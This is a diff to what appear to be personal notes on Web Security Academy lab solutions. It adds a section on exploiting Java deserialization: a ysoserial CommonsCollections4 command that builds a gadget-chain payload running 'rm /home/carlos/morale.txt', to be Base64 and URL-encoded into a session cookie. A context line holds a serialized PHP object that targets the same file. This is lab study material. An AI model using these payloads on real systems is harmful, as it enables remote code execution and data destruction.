@@ -474,6 +474,21 @@ O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
 
 ---
 
+### Exploiting Java deserialization with Apache Commons
+
+**Methodology:** The session cookie is a serialized Java object and the app has Apache Commons Collections on the classpath. Use ysoserial to build a CommonsCollections4 gadget-chain payload that runs a command, then Base64 + URL-encode it into the cookie.
+
+**Payload(s):**
+
+Generate the payload (Java 15 and below):
+```
+java -jar ysoserial-all.jar CommonsCollections4 'rm /home/carlos/morale.txt' | base64
+```
+
+Then replace the session cookie with the output and URL-encode the whole cookie.
+
+---
+
 ## Information disclosure
 
 ### Information disclosure in version control history
